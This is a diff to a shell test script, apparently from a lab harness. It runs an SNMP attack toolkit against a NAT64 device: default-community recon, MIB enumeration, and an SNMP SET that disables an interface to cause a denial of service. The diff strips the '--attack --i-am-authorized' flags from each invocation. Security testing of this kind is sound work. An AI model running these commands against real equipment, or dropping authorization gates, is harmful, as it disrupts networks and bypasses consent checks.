@@ -74,7 +74,7 @@ else no "no conntrack binding generated on nat64"; fi
 
 # ---------------------------------------------------------------- 1. snmp-recon
 echo "== snmp-recon =="
-on attacker $PT snmp snmp-recon -i eth1 --attack --i-am-authorized \
+on attacker $PT snmp snmp-recon -i eth1 \
    --target "$NAT64_V6" --agent "$NAT64_V6" --agent-mac "$NAT64_MAC" \
    --communities "public,private,cable,cisco" --timeout 4 >/tmp/nat64-recon.log 2>&1
 sed 's/^/    /' /tmp/nat64-recon.log
@@ -98,7 +98,7 @@ except Exception:
 s.close()
 " >/dev/null 2>&1
 sleep 0.5
-on attacker $PT snmp snmp-transition-enum -i eth1 --attack --i-am-authorized \
+on attacker $PT snmp snmp-transition-enum -i eth1 \
    --target "$NAT64_V6" --agent "$NAT64_V6" --agent-mac "$NAT64_MAC" \
    --community public --mib all --max-rows 50 --timeout 4 >/tmp/nat64-enum.log 2>&1
 sed 's/^/    /' /tmp/nat64-enum.log
@@ -114,7 +114,7 @@ echo "$ENUM" | grep -q "1.3.6.1.2.1.234.1"   && ok "[attacker-observable] NATV2-
 # ---------------------------------------------------------------- 3. snmp-set-abuse
 echo "== snmp-set-abuse =="
 read_adminstatus(){
-  on attacker $PT snmp snmp-transition-enum -i eth1 --attack --i-am-authorized \
+  on attacker $PT snmp snmp-transition-enum -i eth1 \
      --target "$NAT64_V6" --agent "$NAT64_V6" --agent-mac "$NAT64_MAC" \
      --community public --base-oid "1.3.6.1.2.1.2.2.1.7" --max-rows 5 --timeout 4 2>/dev/null \
    | sed 's/\x1b\[[0-9;]*m//g' \
@@ -125,7 +125,7 @@ PRE_ADMIN=$(read_adminstatus)
 PRE_PING=$(on client6 ping -c2 -W2 "$SRV64" 2>&1 | grep -oE '[0-9]+ received' | grep -oE '^[0-9]+')
 echo "  [attacker-observable] pre-SET ifAdminStatus.2=${PRE_ADMIN:-?} ; [lab-instrumented] client6 ping=${PRE_PING:-0}/2"
 
-on attacker $PT snmp snmp-set-abuse -i eth1 --attack --i-am-authorized \
+on attacker $PT snmp snmp-set-abuse -i eth1 \
    --target "$NAT64_V6" --agent "$NAT64_V6" --agent-mac "$NAT64_MAC" \
    --community private --oid "1.3.6.1.2.1.2.2.1.7.2" --value 2 --vtype int --timeout 4 \
    >/tmp/nat64-set-priv.log 2>&1
@@ -147,7 +147,7 @@ if ! echo "$POST_LINK" | grep -qE '<[^>]*\bUP\b[^>]*>' && [ "${PRE_PING:-0}" -ge
 else no "lab-instrumented DoS check failed (link=${POST_LINK} ping=${POST_PING:-0})"; fi
 
 restore_nat64; sleep 0.5
-on attacker $PT snmp snmp-set-abuse -i eth1 --attack --i-am-authorized \
+on attacker $PT snmp snmp-set-abuse -i eth1 \
    --target "$NAT64_V6" --agent "$NAT64_V6" --agent-mac "$NAT64_MAC" \
    --community public --oid "1.3.6.1.2.1.2.2.1.7.2" --value 2 --vtype int --timeout 4 \
    >/tmp/nat64-set-pub.log 2>&1
